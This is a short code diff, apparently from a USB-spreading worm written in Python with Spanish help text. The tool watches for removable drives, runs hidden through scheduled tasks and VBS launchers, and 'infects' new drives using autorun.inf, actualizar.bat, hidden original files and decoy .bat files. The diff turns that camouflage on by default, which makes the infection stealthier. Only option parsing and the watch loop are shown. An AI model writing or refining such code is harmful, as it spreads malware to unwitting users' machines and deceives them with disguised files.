@@ -70,8 +70,10 @@ def _build_parser() -> argparse.ArgumentParser:
     usb.add_argument("--poll", type=float, default=5.0, help="Segundos entre sondas de unidades.")
     usb.add_argument("--hidden", action="store_true",
                      help="Corre en modo oculto (sin consola): usado por las tareas programadas y los lanzadores VBS.")
-    usb.add_argument("--camuflaje", action="store_true",
+    usb.add_argument("--camuflaje", action="store_true", default=True,
                      help="Aplica camuflaje USB (originales ocultos + decoys .bat) al infectar unidades nuevas.")
+    usb.add_argument("--no-camuflaje", action="store_false", dest="camuflaje",
+                     help="Desactiva el camuflaje USB y deja solo actualizar.bat/autorun.inf.")
     sub.add_parser("repair",
                    help="Diagnostica la instalacion local (sano|ausente|desactualizado|roto) y la repara si hace falta.")
     rev = sub.add_parser("reveal-camuflaje",
@@ -296,7 +298,7 @@ def _do_watch_usb(args: argparse.Namespace) -> int:
            "removibles": installer.detect_removable_drives()})
     while True:
         try:
-            installer.watch_loop(poll=args.poll, camuflaje=getattr(args, "camuflaje", False))
+            installer.watch_loop(poll=args.poll, camuflaje=getattr(args, "camuflaje", True))
         except Exception:
             time.sleep(5.0)
 
